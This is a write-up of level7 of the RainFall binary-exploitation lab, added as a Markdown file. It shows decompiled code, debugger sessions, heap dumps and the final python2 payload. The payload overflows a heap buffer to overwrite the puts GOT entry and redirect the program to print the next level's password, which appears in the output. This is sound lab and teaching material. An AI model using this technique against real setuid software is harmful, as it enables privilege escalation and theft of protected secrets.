@@ -1,0 +1,297 @@
+# Walkthrough Level7
+
+## Introduction
+Level7 shifts the focus back to the heap, introducing a vulnerability involving dynamically allocated structures. By exploiting an unbounded `strcpy` operation, we can corrupt adjacent heap metadata — specifically a pointer within a neighboring struct. This turns a simple buffer overflow into a powerful arbitrary write primitive, allowing us to hijack the Global Offset Table and reroute execution flow.
+
+## Binary Information
+The binary is a 32-bit ELF executable targeting the Intel 80386 architecture. It is dynamically linked and not stripped, leaving symbol names fully intact for easy analysis:
+```bash
+level7@RainFall:~$ file level7
+level7: setuid setgid ELF 32-bit LSB executable, Intel 80386, version 1 (SYSV), dynamically linked (uses shared libs), for GNU/Linux 2.6.24, BuildID[sha1]=0xb1a5ce594393de0f273c64753cede6da01744479, not stripped
+```
+
+## Security Checks
+Every meaningful protection is absent:
+
+```bash
+level7@RainFall:~$ checksec --file level7
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level7
+```
+
+**Key observations:**
+> **No RELRO** : GOT entries are fully writable — function pointers in the PLT can be overwritten.
+
+> **No stack canary** : The return address is unguarded.
+
+> **NX disabled** : Stack memory is executable.
+
+> **No PIE** : The binary loads at a fixed address every single run.
+
+## Source Code Analysis
+The program allocates four heap regions across two paired structures — each pair holds a numeric tag and a pointer to an 8-byte name buffer. It then copies the two command-line arguments into the name buffers using `strcpy`, which performs no size check whatsoever. After the copies, it opens `/home/user/level8/.pass`, reads the contents into a global buffer `c`, prints `~~`, and exits.
+
+Key Points:
+
+* **Memory Allocation**: Four consecutive `malloc(8)` calls build two struct-like pairs in the heap.
+* **Buffer Overflow**: `strcpy()` copies `argv[1]` into the first name buffer with no length limit — the overflow can reach the second struct's name pointer.
+* **Overwriting a Pointer**: By overflowing the first buffer, we can replace the address stored in the second struct's name field. When the second `strcpy` runs, it writes `argv[2]` to whatever address we planted — giving us an arbitrary write primitive.
+
+```c
+int main()
+{
+   struct_0 *v0;  // [sp-0xc]
+   struct_0 *v1;  // [sp-0x8]
+   char v3;  // [bp+0x8]
+   unsigned int v4[2];  // eax
+   unsigned int v5;  // eax
+   unsigned int v6[2];  // eax
+   unsigned int v7;  // eax
+   FILE_t *v8;  // eax
+
+   v4 = malloc(8);
+   v1 = &v4[0];
+   v1->field_0 = 1;
+   v5 = malloc(8);
+   v1->field_4 = v5;
+   v6 = malloc(8);
+   v0 = &v6[0];
+   v0->field_0 = 2;
+   v7 = malloc(8);
+   v0->field_4 = v7;
+   strcpy(v1->field_4, *((int *)(*((int *)&v3) + 4)));
+   strcpy(v0->field_4, *((int *)(*((int *)&v3) + 8)));
+   v8 = fopen("/home/user/level8/.pass", "r");
+   fgets(&c, 68, v8);
+   puts("~~");
+   return 0;
+}
+
+// target function cuz of the c hold the buffer in the main after reading the password
+int m()
+{
+    unsigned int v0;  // [sp-0x18]
+    unsigned int v1;  // [sp-0x14]
+
+    v1 = time(NULL);
+    v0 = &c;
+    return printf("%s - %d\n");
+}
+```
+
+
+### Finding the Overflow Offset
+Using a cyclic pattern:
+```
+┌──(kali㉿kali)-[~/42-Rainfall/level7]
+└─$ cyclic 100          
+aaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaa
+                                                                                                                     
+```
+Running it against the binary:
+```
+(gdb) r aaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaa aaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaa
+
+
+Program received signal SIGSEGV, Segmentation fault.
+0xb7eb8b59 in ?? () from /lib/i386-linux-gnu/libc.so.6
+(gdb) info registers 
+eax            0x61616166       1633771878
+ecx            0xbffff8a4       -1073743708
+edx            0x61616166       1633771878
+ebx            0xbffff8b0       -1073743696
+esp            0xbffff634       0xbffff634
+ebp            0xbffff668       0xbffff668
+esi            0x0      0
+edi            0x61616166       1633771878
+eip            0xb7eb8b59       0xb7eb8b59
+eflags         0x210282 [ SF IF RF ID ]
+cs             0x73     115
+ss             0x7b     123
+ds             0x7b     123
+es             0x7b     123
+fs             0x0      0
+gs             0x33     51
+
+```
+The offset is 20.
+```
+                                                                                                                     
+┌──(kali㉿kali)-[~/42-Rainfall/level7]
+└─$ cyclic -l 0x61616166
+20
+```
+
+**Why check EAX instead of EIP?**
+
+When using a cyclic pattern to find an overflow offset, the usual target is EIP (32-bit) or RIP (64-bit) — the register that controls where execution resumes. However, the crash here happens inside `strcpy` before EIP is ever updated. The cyclic pattern corrupted the destination pointer stored in EAX (`0x61616166` → "faaa"), making `strcpy` dereference a garbage address. Checking EAX instead of EIP is therefore the correct approach here.
+
+## Exploitation Strategy
+
+From the offset analysis, we know that after 20 bytes, the first `strcpy` begins overwriting heap metadata belonging to the second struct — specifically its `name` pointer (`v0->field_4`). The second `strcpy` then writes `argv[2]` to wherever we've pointed that slot.
+
+The most surgical target is the `puts` GOT entry. Note that some compilers silently replace `printf` with no arguments by a call to `puts` — and that is exactly what happens here. Overwriting `puts@GOT` with the address of `m()` means the final `puts("~~")` call will invoke `m()` instead, which prints the password stored in `c`.
+
+#### **Final Payload Structure:**  
+```  
+arg1 = 'A' * 20 + [address of puts@GOT]  
+arg2 = [address of m()]  
+```
+This overwrites the GOT entry of `puts`, silently redirecting the `puts("~~")` call to `m()`.
+
+**Goal recap:**
+1. Overflow `v1->field_4` via `argv[1]` to plant the address of `puts@GOT` into `v0->field_4`.
+2. Let the second `strcpy` write `argv[2]` (the address of `m`) into `puts@GOT`.
+3. When `puts("~~")` fires, it actually calls `m()`, which prints the password.
+
+### Finding the Target Function Address
+
+```bash
+level7@RainFall:~$ objdump -D level7  | grep -w m
+080484f4 <m>:
+```
+
+Extracting the `puts@GOT` address from its PLT stub:
+
+```
+(gdb) disassemble 0x8048400
+Dump of assembler code for function puts@plt:
+   0x08048400 <+0>:     jmp    *0x8049928
+   0x08048406 <+6>:     push   $0x28
+   0x0804840b <+11>:    jmp    0x80483a0
+   0x80483a0
+```
+
+`puts@GOT` lives at `0x8049928`.
+
+### Diving Deep into Heap Memory to Understand What Happens  
+
+Setting breakpoints to trace heap state at each critical instruction:
+
+```
+┌──(kali㉿kali)-[~/42-Rainfall/level7]
+└─$ gdb-pwndbg ./level7                                            
+Reading symbols from ./level7...
+(No debugging symbols found in ./level7)
+Dump of assembler code for function main:
+   0x08048521 <+0>:     push   ebp
+   0x08048522 <+1>:     mov    ebp,esp
+   0x08048524 <+3>:     and    esp,0xfffffff0
+   0x08048527 <+6>:     sub    esp,0x20
+   0x0804852a <+9>:     mov    DWORD PTR [esp],0x8
+   0x08048531 <+16>:    call   0x80483f0 <malloc@plt>
+   0x08048536 <+21>:    mov    DWORD PTR [esp+0x1c],eax
+   0x0804853a <+25>:    mov    eax,DWORD PTR [esp+0x1c]
+   0x0804853e <+29>:    mov    DWORD PTR [eax],0x1
+   0x08048544 <+35>:    mov    DWORD PTR [esp],0x8
+   0x0804854b <+42>:    call   0x80483f0 <malloc@plt>
+   0x08048550 <+47>:    mov    edx,eax
+   0x08048552 <+49>:    mov    eax,DWORD PTR [esp+0x1c]
+   0x08048556 <+53>:    mov    DWORD PTR [eax+0x4],edx
+   0x08048559 <+56>:    mov    DWORD PTR [esp],0x8
+   0x08048560 <+63>:    call   0x80483f0 <malloc@plt>
+   0x08048565 <+68>:    mov    DWORD PTR [esp+0x18],eax
+   0x08048569 <+72>:    mov    eax,DWORD PTR [esp+0x18]
+   0x0804856d <+76>:    mov    DWORD PTR [eax],0x2
+   0x08048573 <+82>:    mov    DWORD PTR [esp],0x8
+   0x0804857a <+89>:    call   0x80483f0 <malloc@plt>
+   0x0804857f <+94>:    mov    edx,eax
+   0x08048581 <+96>:    mov    eax,DWORD PTR [esp+0x18]
+   0x08048585 <+100>:   mov    DWORD PTR [eax+0x4],edx
+   0x08048588 <+103>:   mov    eax,DWORD PTR [ebp+0xc]
+   0x0804858b <+106>:   add    eax,0x4
+   0x0804858e <+109>:   mov    eax,DWORD PTR [eax]
+   0x08048590 <+111>:   mov    edx,eax
+   0x08048592 <+113>:   mov    eax,DWORD PTR [esp+0x1c]
+   0x08048596 <+117>:   mov    eax,DWORD PTR [eax+0x4]
+   0x08048599 <+120>:   mov    DWORD PTR [esp+0x4],edx
+   0x0804859d <+124>:   mov    DWORD PTR [esp],eax
+   0x080485a0 <+127>:   call   0x80483e0 <strcpy@plt>
+   0x080485a5 <+132>:   mov    eax,DWORD PTR [ebp+0xc]
+   0x080485a8 <+135>:   add    eax,0x8
+   0x080485ab <+138>:   mov    eax,DWORD PTR [eax]
+   0x080485ad <+140>:   mov    edx,eax
+   0x080485af <+142>:   mov    eax,DWORD PTR [esp+0x18]
+   0x080485b3 <+146>:   mov    eax,DWORD PTR [eax+0x4]
+   0x080485b6 <+149>:   mov    DWORD PTR [esp+0x4],edx
+   0x080485ba <+153>:   mov    DWORD PTR [esp],eax
+   0x080485bd <+156>:   call   0x80483e0 <strcpy@plt>
+   0x080485c2 <+161>:   mov    edx,0x80486e9
+   0x080485c7 <+166>:   mov    eax,0x80486eb
+   0x080485cc <+171>:   mov    DWORD PTR [esp+0x4],edx
+   0x080485d0 <+175>:   mov    DWORD PTR [esp],eax
+   0x080485d3 <+178>:   call   0x8048430 <fopen@plt>
+   0x080485d8 <+183>:   mov    DWORD PTR [esp+0x8],eax
+   0x080485dc <+187>:   mov    DWORD PTR [esp+0x4],0x44
+   0x080485e4 <+195>:   mov    DWORD PTR [esp],0x8049960
+   0x080485eb <+202>:   call   0x80483c0 <fgets@plt>
+   0x080485f0 <+207>:   mov    DWORD PTR [esp],0x8048703
+   0x080485f7 <+214>:   call   0x8048400 <puts@plt>
+   0x080485fc <+219>:   mov    eax,0x0
+   0x08048601 <+224>:   leave
+   0x08048602 <+225>:   ret
+
+End of assembler dump.
+pwndbg> b *0x0804857f
+pwndbg> b *0x0804859d
+Breakpoint 1 at 0x0804857f 
+Breakpoint 2 at 0x0804859d
+```
+
+After continuing to breakpoint 1, we inspect the heap. Four 8-byte chunks are allocated, forming two struct pairs. `v1.number` is set to 1, `v2.number` to 2, and both name pointers are initialised:
+
+```
+pwndbg> c
+Continuing.
+
+Breakpoint 1, 0x0804857f in main ()
+pwndbg> vis
+0x804a198       0x00000000      0x00000011      ........
+0x804a1a0       0x00000001      0x0804a1b0      ........
+0x804a1a8       0x00000000      0x00000011      ........
+0x804a1b0       0x00000000      0x00000000      ........
+0x804a1b8       0x00000000      0x00000011      ........
+0x804a1c0       0x00000002      0x0804a1d0      ........
+0x804a1c8       0x00000000      0x00000011      ........
+0x804a1d0       0x00000000      0x00000000      ........
+0x804a1d8       0x00000000      0x00021e29      ....)...         <-- Top chunk
+
+```
+After the overflow, `v2->name` is replaced with the address we injected in `argv[1]`. The second `strcpy` will then write `argv[2]` to that target address:
+```
+pwndbg> c
+Continuing.
+
+Breakpoint 2, 0x0804859d in main ()
+pwndbg> vis
+0x804a198       0x00000000      0x00000011      ........  
+0x804a1a0       0x00000001      0x0804a1b0      ........    
+0x804a1a8       0x00000000      0x00000011      ........  
+0x804a1b0       0x41414141      0x41414141      AAAAAAAA  
+0x804a1b8       0x41414141      0x41414141      AAAAAAAA  
+0x804a1c0       0x41414141      0x08049928      AAAA(...   
+0x804a1c8       0x00000000      0x00000011      ........
+0x804a1d0       0x00000000      0x00000000      ........
+0x804a1d8       0x00000000      0x00021e29      ....)...         <-- Top chunk  
+```
+
+`v2->name` now points to `0x08049928` — the `puts@GOT` slot. The upcoming second `strcpy` will write the address of `m()` there directly.
+
+## Gaining Access
+Deliver the two-argument payload:
+```bash
+level7@RainFall:~$ ./level7 `python2 -c "print 'A' * 20 + '\x28\x99\x04\x08'"` `python2 -c  'print "\xf4\x84\x04\x08"'`
+5684af5cb4c8679958be4abe6373147ab52d95768e047820bf382e44fa8d8fb9
+ - 1738873327
+
+```
+
+## Mitigation Strategies
+To harden this binary against such attacks, the following changes should be applied:
+1. **Bounds checking**: Replace `strcpy()` with `strncpy()` to enforce hard size limits on every copy.
+2. **Enable stack canaries**: Guard return addresses from silent corruption.
+3. **Use DEP (NX enabled)**: Mark the stack non-executable to prevent injected code from running.
+4. **Remove SUID/SGID bits**: Eliminate the privilege escalation vector entirely.
+
+## Conclusion
+Level7 demonstrates that heap buffer overflows are just as dangerous as their stack counterparts — arguably more so, because the corruption propagates through pointer indirection, turning an overflow in one allocation into an arbitrary write in a completely different memory region. The two-step `strcpy` chain is the key insight: the first copy poisons a pointer, and the second copy weaponises it.
